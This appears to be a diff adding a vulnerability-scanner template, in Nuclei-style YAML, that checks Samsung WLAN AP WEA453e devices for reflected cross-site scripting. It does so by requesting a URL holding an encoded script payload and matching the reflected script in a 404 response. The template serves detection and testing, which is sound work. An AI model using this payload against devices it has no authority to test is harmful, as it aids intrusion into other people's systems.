@@ -1,0 +1,27 @@
+id: samsung-wlan-ap-xss
+info:
+  name: Samsung WLAN AP WEA453e - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - samsung
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/%3Cscript%3Ealert(document.domain)%3C/script%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - /tmp/www/<script>alert(document.domain)</script>
+  - type: status
+    status:
+    - 404
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
